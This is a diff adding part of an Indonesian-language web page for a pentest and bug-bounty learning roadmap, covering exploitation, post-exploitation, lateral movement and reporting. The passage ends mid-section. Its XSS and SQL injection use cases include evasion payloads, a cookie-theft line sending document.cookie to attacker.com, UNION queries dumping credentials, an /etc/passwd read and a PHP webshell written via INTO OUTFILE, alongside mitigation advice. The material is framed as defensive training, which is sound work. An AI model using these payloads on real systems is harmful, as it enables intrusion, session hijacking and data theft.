+                                <div><a class="rname" href="https://dl.acm.org/doi/10.1145/263244.263267"
+                                        target="_blank">Differential Testing for Software – McKeeman (ACM)</a><span
+                                        class="rdesc">Fondasi matematis kenapa differential analysis valid</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.7</span><span class="chtitle">Exploitation — Deterministic
+                            Strike</span><span class="chevron">▶</span></div>
+                    <div class="badge b-weapon">Fase III · Persenjataan</div>
+                    <div class="tagline">Memicu kerentanan dengan kepastian 99% — eksekusi tervalidasi.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Exploit chaining: menggabungkan 2+ bug menjadi critical</li>
+                            <li>SSRF-to-RCE via cloud metadata service (AWS IMDSv1)</li>
+                            <li>XSS-to-ATO via session hijacking & DOM clobbering</li>
+                            <li>SQL injection: data extraction, file read/write, OOB</li>
+                            <li>Race condition exploitation (TOCTOU, limit bypass)</li>
+                            <li>Deserialization exploitation full chain</li>
+                        </ul>
+                        <div class="slabel">Modul Lanjutan</div>
+                        <ul class="ulist">
+                            <li>OAuth2 attack chains: token leakage, redirect hijack</li>
+                            <li>JWT attacks: alg:none, RS256→HS256, kid injection</li>
+                            <li>CORS misconfiguration full exploitation</li>
+                            <li>Subdomain takeover — exploit lifecycle</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://book.hacktricks.xyz/"
+                                        target="_blank">HackTricks</a><span class="rdesc">Wiki exploit chaining
+                                        terlengkap — referensi aktif komunitas</span></div>
+                            </li>
+                            <li><span class="rtag rpaper">Paper</span>
+                                <div><a class="rname"
+                                        href="https://www.usenix.org/legacy/publications/library/proceedings/sec01/full_papers/bishop/bishop.pdf"
+                                        target="_blank">Race Conditions in File Systems – Bishop & Dilger (USENIX)</a><span
+                                        class="rdesc">Model TOCTOU — fondasi akademis race condition exploitation</span>
+                                </div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://portswigger.net/research/oauth-2-0-the-state-of-oauth-hacking"
+                                        target="_blank">PortSwigger: OAuth 2.0 Hacking State</a><span
+                                        class="rdesc">Teknik serangan OAuth2 end-to-end</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- ESCALATE -->
+        <div class="phase" id="phase-escalate">
+            <div class="grid">
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.8</span><span
+                            class="chtitle">Post-Exploitation</span><span class="chevron">▶</span></div>
+                    <div class="badge b-escalate">Fase IV · Eskalasi</div>
+                    <div class="tagline">Mengamankan pijakan setelah pintu terbuka.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Environment analysis: OS, kernel, user, network interface</li>
+                            <li>Privilege discovery: sudo, SUID, capabilities, sudoers</li>
+                            <li>Internal recon: process list, open ports, cron jobs</li>
+                            <li>Credential hunting: config files, env vars, bash history</li>
+                            <li>Persistence: crontab, systemd service, .bashrc, SSH key</li>
+                        </ul>
+                        <div class="slabel">Modul Cloud (Modern)</div>
+                        <ul class="ulist">
+                            <li>Cloud metadata service exploitation (AWS, GCP, Azure IMDS)</li>
+                            <li>IAM privilege escalation via misconfigured roles</li>
+                            <li>Container escape: Docker socket, privileged container</li>
+                            <li>Kubernetes RBAC misconfiguration abuse</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">linpeas</span><span class="pill">pspy</span><span
+                                class="pill">mimikatz</span><span class="pill">BeRoot</span><span class="pill">AWS
+                                CLI</span><span class="pill">kubectl</span></div>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://tryhackme.com/path/outline/jr-penetration-tester"
+                                        target="_blank">TryHackMe: Jr. Penetration Tester Path</a><span
+                                        class="rdesc">Post-exploitation & privilege escalation (guided)</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://github.com/carlospolop/PEASS-ng"
+                                        target="_blank">PEASS-ng (linpeas/winpeas) – GitHub</a><span
+                                        class="rdesc">Automated privilege escalation discovery</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://cloudsecdocs.com/"
+                                        target="_blank">CloudSecDocs</a><span class="rdesc">Panduan post-exploitation di
+                                        cloud environment</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.9</span><span class="chtitle">Lateral Movement</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-escalate">Fase IV · Eskalasi</div>
+                    <div class="tagline">Berpindah antar sistem dalam satu infrastruktur — mengikuti trust relationship.
+                    </div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Trust relationship mapping: SSH keys, service accounts</li>
+                            <li>Pass-the-hash, pass-the-ticket (Kerberos)</li>
+                            <li>Credential reuse across services dalam satu infrastruktur</li>
+                            <li>Pivoting: SSH tunneling, SOCKS proxy via compromised host</li>
+                            <li>Internal service discovery (SMB, NFS, internal APIs, DB)</li>
+                        </ul>
+                        <div class="slabel">Framework & Teknik Lanjutan</div>
+                        <ul class="ulist">
+                            <li>MITRE ATT&CK TA0008 — lateral movement taxonomy</li>
+                            <li>Active Directory: BloodHound path analysis, Kerberoasting</li>
+                            <li>DCSync, AS-REP Roasting, Golden/Silver Ticket</li>
+                            <li>Cloud lateral movement: AssumeRole, cross-account trust</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">BloodHound</span><span class="pill">CrackMapExec</span><span
+                                class="pill">impacket</span><span class="pill">chisel</span><span
+                                class="pill">ligolo-ng</span></div>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://attack.mitre.org/tactics/TA0008/"
+                                        target="_blank">MITRE ATT&CK – Lateral Movement (TA0008)</a><span
+                                        class="rdesc">Peta ontologis perpindahan antar sistem dari MITRE</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://www.ired.team/offensive-security/lateral-movement"
+                                        target="_blank">Red Team Notes – Lateral Movement</a><span class="rdesc">Catatan
+                                        teknis mendalam dan selalu diperbarui</span></div>
+                            </li>
+                            <li><span class="rtag rpaid">Paid</span>
+                                <div><a class="rname" href="https://www.hackthebox.com/hacker/pro-labs"
+                                        target="_blank">HackTheBox Pro Labs – Offshore</a><span class="rdesc">Simulasi
+                                        Active Directory enterprise + lateral movement</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.10</span><span class="chtitle">Root Cause
+                            Analysis</span><span class="chevron">▶</span></div>
+                    <div class="badge b-escalate">Fase IV · Eskalasi</div>
+                    <div class="tagline">Membedah anatomi bug hingga level kode atau protokol.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Isolasi variabel penyebab — why does this bug exist?</li>
+                            <li>Code path tracing: source → sink analysis</li>
+                            <li>Reproducibility test: variasi environment & kondisi</li>
+                            <li>Version-specific analysis: changelog, diff, CVE correlation</li>
+                            <li>Patch analysis: membaca patch untuk menemukan bypass</li>
+                        </ul>
+                        <div class="slabel">Metodologi Formal</div>
+                        <ul class="ulist">
+                            <li>5-Why analysis untuk logic bug</li>
+                            <li>Fault tree analysis untuk sistem kompleks</li>
+                            <li>NIST SP 800-40 Rev.3 framework</li>
+                            <li>Variant analysis: mencari bug serupa di codebase yang sama</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rpaper">Paper</span>
+                                <div><a class="rname"
+                                        href="https://csrc.nist.gov/publications/detail/sp/800-40/rev-3/final"
+                                        target="_blank">NIST SP 800-40 Rev.3</a><span class="rdesc">Standar
+                                        internasional root cause analysis kerentanan</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://googleprojectzero.blogspot.com/"
+                                        target="_blank">Google Project Zero Blog</a><span class="rdesc">Contoh root cause
+                                        analysis kerentanan nyata oleh peneliti top</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://cve.mitre.org/" target="_blank">MITRE CVE
+                                        Database</a><span class="rdesc">Referensi root cause per CVE untuk studi
+                                        kasus</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- FINALIZE -->
+        <div class="phase" id="phase-finalize">
+            <div class="grid">
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.11</span><span class="chtitle">Stability &
+                            Reliability</span><span class="chevron">▶</span></div>
+                    <div class="badge b-finalize">Fase V · Finalisasi</div>
+                    <div class="tagline">Memastikan exploit tidak merusak sistem dan selalu berhasil dalam berbagai kondisi.
+                    </div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Jitter handling: timing sensitivity & network variability</li>
+                            <li>Memory cleanup: tidak meninggalkan artefak berbahaya</li>
+                            <li>Payload optimization: ukuran & latency minimal</li>
+                            <li>Idempotency: exploit bisa dijalankan ulang tanpa kerusakan</li>
+                            <li>Environment variance: staging vs production behavior</li>
+                        </ul>
+                        <div class="slabel">Modul Lanjutan</div>
+                        <ul class="ulist">
+                            <li>Safe exploitation: menghindari data loss / service disruption</li>
+                            <li>Rate limiting awareness dalam exploit loop</li>
+                            <li>Rollback plan untuk setiap tahap eksploitasi</li>
+                            <li>PoC hardening: parameter validation sebelum eksekusi</li>
+                            <li>Multi-environment testing: dev, staging, production behavior</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://www.exploit-db.com/"
+                                        target="_blank">Exploit-DB</a><span class="rdesc">Studi kasus exploit stabil —
+                                        analisis struktur PoC yang baik</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://docs.hackerone.com/en/articles/8476468-how-to-write-a-good-vulnerability-report"
+                                        target="_blank">HackerOne: Writing Good Reports</a><span class="rdesc">Panduan
+                                        stability testing dalam konteks bug bounty</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.12</span><span class="chtitle">Documentation &
+                            Reporting</span><span class="chevron">▶</span></div>
+                    <div class="badge b-finalize">Fase V · Finalisasi</div>
+                    <div class="tagline">Mengubah fragment teknis menjadi narasi objektif yang bisa ditindaklanjuti.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Proof of Concept (PoC): video, screenshot, request/response log</li>
+                            <li>CVSS scoring: base, temporal, environmental metrics</li>
+                            <li>Dampak bisnis: CIA triad dalam konteks aset spesifik</li>
+                            <li>Langkah mitigasi struktural (bukan sekedar patch)</li>
+                            <li>Executive summary vs technical detail — dua audiens berbeda</li>
+                        </ul>
+                        <div class="slabel">Modul Tambahan</div>
+                        <ul class="ulist">
+                            <li>Bug bounty platform etiquette: HackerOne, Bugcrowd, Intigriti</li>
+                            <li>Responsible disclosure timeline & komunikasi profesional</li>
+                            <li>Pentest report format: professional deliverable</li>
+                            <li>CVSS 4.0 — perubahan dari CVSS 3.1 dan cara penggunaannya</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://www.first.org/cvss/" target="_blank">FIRST: CVSS
+                                        Calculator & Guide</a><span class="rdesc">Panduan resmi CVSS scoring system
+                                        termasuk CVSS 4.0</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://github.com/juliocesarfort/public-pentesting-reports"
+                                        target="_blank">Public Pentest Reports (GitHub)</a><span class="rdesc">Koleksi
+                                        laporan pentest nyata dari perusahaan ternama</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://bugcrowd.com/resources/levelup"
+                                        target="_blank">Bugcrowd LevelUp – Reporting Skills</a><span class="rdesc">Video
+                                        dan panduan menulis laporan bug yang diterima</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- JOURNALS -->
+        <div class="phase" id="phase-journals">
+            <div style="margin-bottom: 1rem; font-size: 13px; color: var(--text2);">Jurnal akademik dan referensi utama
+                yang memperkuat fondasi metodologi roadmap ini, beserta referensi tambahan yang relevan.</div>
+
+            <div class="jcard">
+                <div class="jtitle">1. Differential Testing for Software — McKeeman (1998)</div>
+                <div class="jdesc">ACM Digital Library · <a href="https://dl.acm.org/doi/10.1145/263244.263267"
+                        target="_blank">dl.acm.org/doi/10.1145/263244.263267</a><br>Fondasi matematis mengapa
+                    perbandingan dua output dari input yang sama adalah cara valid menemukan logic bug tanpa akses kode.
+                    Mendukung metodologi differential analysis di Chapter 2, 4, dan 6.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">2. Fuzzing: Art, Science, and Engineering — Manès et al. (IEEE TSE, 2019)</div>
+                <div class="jdesc">IEEE Transactions on Software Engineering · <a href="https://arxiv.org/abs/1812.00140"
+                        target="_blank">arxiv.org/abs/1812.00140</a><br>Memetakan fuzzing matrix (Input, Seed, Mutation)
+                    sebagai metodologi sains untuk menemukan kerentanan. Landasan Chapter 4. Meliputi coverage-guided,
+                    blackbox, dan grammar-based fuzzing secara komprehensif.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">3. Race Conditions in File Systems — Bishop & Dilger (USENIX Security)</div>
+                <div class="jdesc">USENIX Security · <a
+                        href="https://www.usenix.org/legacy/publications/library/proceedings/sec01/full_papers/bishop/bishop.pdf"
+                        target="_blank">usenix.org ↗</a><br>Model formal TOCTOU (Time-of-Check to Time-of-Use) — fondasi
+                    akademis race condition exploitation di Chapter 7.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">4. HTTP Desync Attacks: Request Smuggling Reborn — James Kettle (Black Hat USA)</div>
+                <div class="jdesc">PortSwigger Research · <a
+                        href="https://portswigger.net/research/http-desync-attacks-request-smuggling-reborn"
+                        target="_blank">portswigger.net/research ↗</a><br>Bukti praktis paling kuat tentang differential
+                    analysis pada header Content-Length dan Transfer-Encoding yang memicu zero-day skala infrastruktur
+                    global. Contoh nyata Chapter 4 dan 6.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">5. NIST Special Publication 800-40 Revision 3 — NIST</div>
+                <div class="jdesc">National Institute of Standards and Technology · <a
+                        href="https://csrc.nist.gov/publications/detail/sp/800-40/rev-3/final"
+                        target="_blank">csrc.nist.gov ↗</a><br>Standar operasional internasional root cause analysis yang
+                    berfokus pada unit fundamental sistem. Kerangka kerja formal untuk Chapter 10.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">6. MITRE ATT&CK — Lateral Movement (TA0008)</div>
+                <div class="jdesc">MITRE Corporation · <a href="https://attack.mitre.org/tactics/TA0008/"
+                        target="_blank">attack.mitre.org/tactics/TA0008</a><br>Peta ontologis yang digunakan oleh
+                    industri keamanan global untuk mendefinisikan perpindahan antar sistem. Kerangka klasifikasi Chapter 9.
+                </div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">7. The Web Application Hacker's Handbook — Stuttard & Pinto (Tambahan)</div>
+                <div class="jdesc">Wiley · Buku referensi web hacking paling komprehensif. Mendukung Chapter 3–7 secara
+                    keseluruhan. Tersedia di perpustakaan digital O'Reilly.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">8. Bug Bounty Bootcamp — Vickie Li (Tambahan)</div>
+                <div class="jdesc">No Starch Press · <a href="https://nostarch.com/bug-bounty-bootcamp"
+                        target="_blank">nostarch.com ↗</a><br>Panduan praktis bug bounty dari recon hingga reporting,
+                    cocok melengkapi seluruh fase roadmap dengan pendekatan bug bounty hunter.</div>
+            </div>
+
+            <div class="jcard">
+                <div class="jtitle">9. A Systematic Study of the Security Implications of LLM Prompting (Lanjutan)</div>
+                <div class="jdesc">Untuk yang ingin mengeksplorasi intersection AI x Security — <a
+                        href="https://arxiv.org/abs/2307.10490" target="_blank">arxiv.org/abs/2307.10490</a><br>Relevan
+                    untuk modern attack surface di aplikasi berbasis LLM.</div>
+            </div>
+
+        </div>
+
+        <!-- USE CASES -->
+        <div class="phase" id="phase-usecases">
+
+            <div class="note" style="border-color: var(--green);">Use case ini bersifat <strong>defensive</strong> —
+                tujuannya memastikan aplikasi web Anda aman sebelum penyerang menemukannya. Setiap use case mengikuti
+                siklus: <em>Identifikasi → Eksploitasi (PoC) → Validasi → Mitigasi → Verifikasi</em>.</div>
+
+            <!-- UC SELECTOR -->
+            <div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:1.5rem;" id="uc-tabs">
+                <div class="tab active" onclick="showUC('xss',this)">XSS</div>
+                <div class="tab" onclick="showUC('sqli',this)">SQL Injection</div>
+                <div class="tab" onclick="showUC('subdomain',this)">Subdomain Takeover</div>
+                <div class="tab" onclick="showUC('deface',this)">Defacement</div>
+                <div class="tab" onclick="showUC('bonus',this)">Bonus: IDOR & CSRF</div>
+            </div>
+
+            <!-- XSS -->
+            <div class="uc active" id="uc-xss">
+                <div style="margin-bottom:1rem;">
+                    <div style="font-size:16px;font-weight:600;margin-bottom:4px;">Use Case 1 — Cross-Site Scripting (XSS)
+                    </div>
+                    <div style="font-size:12px;color:var(--text2);">Tujuan: Memastikan tidak ada titik masuk yang dapat
+                        mengeksekusi script arbitrary di browser korban.</div>
+                </div>
+
+                <div class="uc-flow">
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">01</span><span class="step-title">Pemetaan Input
+                                Points</span><span class="step-phase">Recon</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Yang Dicari</div>
+                            <ul class="ulist">
+                                <li>Semua input yang merefleksikan nilai ke HTML response: search bar, komentar, profil,
+                                    URL parameter</li>
+                                <li>Input yang disimpan di database lalu ditampilkan ke user lain (stored XSS)</li>
+                                <li>Aplikasi single-page (React/Vue/Angular) — DOM-based XSS via innerHTML, document.write
+                                </li>
+                                <li>File upload yang hasilnya dirender sebagai HTML/SVG</li>
+                                <li>HTTP response header yang direfleksikan (X-Custom-Header)</li>
+                            </ul>
+                            <div class="slabel">Tools & Teknik</div>
+                            <div class="pills"><span class="pill">Burp Suite Spider</span><span
+                                    class="pill">katana</span><span class="pill">linkfinder</span><span class="pill">grep
+                                    di JS source</span></div>
+                            <div class="slabel">Perintah Contoh</div>
+                            <div class="codebox">katana -u https://target.com -jc -o endpoints.txt
+                                # Cari semua lokasi yang refleksikan parameter
+                                grep -r "innerHTML\|document.write\|eval(" *.js</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">02</span><span class="step-title">Probing — Deteksi
+                                Refleksi</span><span class="step-phase">Probing</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Teknik</div>
+                            <ul class="ulist">
+                                <li>Inject marker unik: <code>xss1234abc</code> — cari apakah muncul di response tanpa
+                                    encoding</li>
+                                <li>Inject karakter sensitif: <code>&lt;"'&gt;</code> — lihat apakah di-encode atau tidak
+                                </li>
+                                <li>Cek context: apakah dalam tag HTML, atribut, JavaScript, atau CSS</li>
+                                <li>Untuk stored: submit payload, login sebagai user lain, cek apakah ter-trigger</li>
+                            </ul>
+                            <div class="slabel">Payload Sonar (Jangan langsung alert)</div>
+                            <div class="codebox"><!-- Marker untuk refleksi -->
+                                xsstest1337
+                                &lt;"'&gt;
+                                ${7*7}</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">03</span><span class="step-title">Eksploitasi —
+                                Proof of Concept</span><span class="step-phase">Weaponize</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Payload Berdasarkan Context</div>
+                            <ul class="ulist">
+                                <li><strong>HTML context:</strong>
+                                    <code>&lt;img src=x onerror=alert(document.domain)&gt;</code></li>
+                                <li><strong>Atribut HTML:</strong> <code>" onmouseover="alert(1)</code></li>
+                                <li><strong>JavaScript context:</strong> <code>';alert(document.domain)//</code></li>
+                                <li><strong>Template literal:</strong> <code>${alert(1)}</code></li>
+                                <li><strong>SVG upload:</strong> <code>&lt;svg onload=alert(1)&gt;</code></li>
+                            </ul>
+                            <div class="slabel">Payload Evasion (jika ada filter)</div>
+                            <div class="codebox"><!-- Case variation -->
+                                &lt;ScRiPt&gt;alert(1)&lt;/ScRiPt&gt;
+                                <!-- HTML entities -->
+                                &lt;img src=x
+                                onerror=&#97;&#108;&#101;&#114;&#116;(1)&gt;
+                                <!-- No parentheses (CSP bypass) -->
+                                &lt;img src=x onerror="window['ale'+'rt'](1)"&gt;
+                                <!-- Polyglot -->
+                                jaVasCript:/*--&gt;&lt;/tItLe&gt;&lt;/sTyLe&gt;&lt;/sCrIpt&gt;&lt;img src=x
+                                onerror=alert(1)//</div>
+                            <div class="slabel">PoC yang Aman untuk Laporan</div>
+                            <div class="codebox"><!-- Gunakan ini, bukan alert yang mengganggu -->
+                                &lt;img src=x
+                                onerror="console.log('XSS:'+document.domain)"&gt;
+                            </div>
+                            <div class="slabel">Tools</div>
+                            <div class="pills"><span class="pill">dalfox</span><span class="pill">XSStrike</span><span
+                                    class="pill">Burp Intruder</span><span class="pill">OWASP ZAP</span></div>
+                            <div class="codebox">dalfox url "https://target.com/search?q=FUZZ" --silence
+                                # Atau scan massal
+                                cat endpoints.txt | dalfox pipe --silence</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">04</span><span class="step-title">Dampak Nyata —
+                                Eskalasi PoC</span><span class="step-phase">Escalate</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Demonstrasikan Dampak Bisnis</div>
+                            <ul class="ulist">
+                                <li>Session hijacking:
+                                    <code>fetch('https://attacker.com/?c='+document.cookie)</code></li>
+                                <li>Credential phishing: inject fake login form via DOM</li>
+                                <li>CSRF via XSS: eksekusi request sebagai korban</li>
+                                <li>Keylogging: addEventListener pada input field</li>
+                                <li>BeEF Hook: kendali browser penuh (untuk pentest authorized)</li>
+                            </ul>
+                            <div class="slabel">Rantai Serangan Realistis</div>
+                            <div class="codebox">Stored XSS di komentar
+                                → Script berjalan saat admin membuka dashboard
+                                → Ambil admin session cookie
+                                → Account takeover admin panel
+                                → Full application compromise</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step" style="border-color: var(--green);">
+                        <div class="step-head"><span class="step-num">05</span><span class="step-title">Mitigasi &
+                                Verifikasi</span><span class="step-phase"
+                                style="background:var(--green-bg);color:var(--green);">Defend</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Mitigasi Wajib (Developer)</div>
+                            <ul class="ulist">
+                                <li><strong>Output encoding:</strong> gunakan library — htmlspecialchars() (PHP),
+                                    DOMPurify (JS), OWASP Java Encoder</li>
+                                <li><strong>Content Security Policy (CSP):</strong>
+                                    <code>Content-Security-Policy: default-src 'self'; script-src 'self'</code></li>
+                                <li><strong>HttpOnly & Secure cookie flag</strong> — mencegah cookie dibaca via JS</li>
+                                <li><strong>Validasi input sisi server</strong> — jangan hanya di frontend</li>
+                                <li><strong>Trusted Types API</strong> untuk aplikasi modern (Chrome)</li>
+                                <li><strong>X-XSS-Protection header</strong> (legacy browser)</li>
+                            </ul>
+                            <div class="slabel">Verifikasi Setelah Patch</div>
+                            <ul class="ulist">
+                                <li>Re-run semua payload dari langkah 03 — pastikan semua gagal</li>
+                                <li>Cek CSP header tidak ada <code>'unsafe-inline'</code> atau
+                                    <code>'unsafe-eval'</code></li>
+                                <li>Test di browser berbeda (Chrome, Firefox, Safari)</li>
+                                <li>Scan ulang dengan dalfox — pastikan 0 finding</li>
+                            </ul>
+                            <div class="slabel">Referensi</div>
+                            <div class="pills"><span class="pill"><a
+                                        href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html"
+                                        target="_blank" style="color:inherit">OWASP XSS Prevention</a></span><span
+                                    class="pill"><a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP"
+                                        target="_blank" style="color:inherit">MDN CSP Guide</a></span></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- SQL INJECTION -->
+            <div class="uc" id="uc-sqli">
+                <div style="margin-bottom:1rem;">
+                    <div style="font-size:16px;font-weight:600;margin-bottom:4px;">Use Case 2 — SQL Injection</div>
+                    <div style="font-size:12px;color:var(--text2);">Tujuan: Memastikan tidak ada query yang bisa
+                        dimanipulasi untuk membocorkan, memodifikasi, atau menghapus data database.</div>
+                </div>
+
+                <div class="uc-flow">
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">01</span><span class="step-title">Pemetaan Input yang
+                                Berinteraksi dengan DB</span><span class="step-phase">Recon</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Target Input</div>
+                            <ul class="ulist">
+                                <li>Login form (username/password)</li>
+                                <li>Search/filter parameter: <code>?id=1</code>, <code>?category=shoes</code></li>
+                                <li>Order/sort parameter: <code>?sort=price&order=asc</code></li>
+                                <li>REST API path parameter: <code>/api/users/123</code></li>
+                                <li>Cookie values yang dipakai dalam query</li>
+                                <li>HTTP headers: User-Agent, Referer (jika dilog ke DB)</li>
+                                <li>XML/JSON body yang diparse ke query</li>
+                            </ul>
+                            <div class="slabel">Tech Stack Detection (menentukan dialek SQL)</div>
+                            <div class="pills"><span class="pill">MySQL/MariaDB</span><span
+                                    class="pill">PostgreSQL</span><span class="pill">MSSQL</span><span
+                                    class="pill">Oracle</span><span class="pill">SQLite</span></div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">02</span><span class="step-title">Deteksi — Error &
+                                Behavioral</span><span class="step-phase">Probing</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Payload Deteksi Awal</div>
+                            <div class="codebox"># Trigger syntax error
+                                '
+                                ''
+                                `
+                                ')
+                                ))
+
+                                # Boolean-based detection (bandingkan response)
+                                ?id=1 AND 1=1 # response normal
+                                ?id=1 AND 1=2 # response berbeda → vulnerable
+
+                                # Time-based blind detection
+                                ?id=1; SLEEP(5)-- # MySQL
+                                ?id=1; pg_sleep(5)-- # PostgreSQL
+                                ?id=1; WAITFOR DELAY '0:0:5'-- # MSSQL</div>
+                            <div class="slabel">Tipe SQLi yang Perlu Ditest</div>
+                            <ul class="ulist">
+                                <li><strong>In-band:</strong> Error-based, Union-based — response langsung</li>
+                                <li><strong>Blind:</strong> Boolean-based, Time-based — inferensi dari perilaku</li>
+                                <li><strong>Out-of-band:</strong> DNS/HTTP request ke server attacker</li>
+                                <li><strong>Second-order:</strong> Payload disimpan, dieksekusi saat aksi lain</li>
+                            </ul>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">03</span><span class="step-title">Eksploitasi — Data
+                                Extraction PoC</span><span class="step-phase">Weaponize</span></div>
+                        <div class="step-body">
+                            <div class="slabel">UNION-based (MySQL)</div>
+                            <div class="codebox"># Cari jumlah kolom
+                                ?id=1 ORDER BY 1--
+                                ?id=1 ORDER BY 2-- # terus hingga error
+
+                                # Extract data
+                                ?id=0 UNION SELECT 1,database(),3--
+                                ?id=0 UNION SELECT 1,table_name,3 FROM information_schema.tables--
+                                ?id=0 UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE
+                                table_name='users'--
+                                ?id=0 UNION SELECT 1,concat(username,':',password),3 FROM users--</div>
+                            <div class="slabel">Blind Boolean (inferensi karakter per karakter)</div>
+                            <div class="codebox"># Cek apakah karakter pertama database name = 'a'
+                                ?id=1 AND SUBSTRING(database(),1,1)='a'--
+                                # Automasi dengan sqlmap:
+                                sqlmap -u "https://target.com/item?id=1" --dbs --batch --level=3 --risk=2</div>
+                            <div class="slabel">Eskalasi: File Read & Write</div>
+                            <div class="codebox"># Baca file (jika FILE privilege)
+                                ?id=0 UNION SELECT 1,LOAD_FILE('/etc/passwd'),3--
+                                # Write webshell (jika OUTFILE privilege & path writable)
+                                ?id=0 UNION SELECT 1,"&lt;?php system($_GET['c']);?&gt;",3 INTO OUTFILE
+                                '/var/www/html/shell.php'--</div>
+                            <div class="slabel">Tools</div>
+                            <div class="pills"><span class="pill">sqlmap</span><span class="pill">Burp Intruder</span><span
+                                    class="pill">ghauri</span></div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">04</span><span class="step-title">Dampak
+                                Nyata</span><span class="step-phase">Escalate</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Rantai Dampak Realistis</div>
+                            <div class="codebox">SQLi di login form
+                                → Bypass auth: admin'--
+                                → Dump tabel users (username + hash password)
+                                → Crack password hash (hashcat, john)
+                                → Login sebagai admin
+                                → Akses data sensitif seluruh user (PII, payment info)
+                                → Potensial: RCE via webshell jika permission memungkinkan</div>
+                            <ul class="ulist">
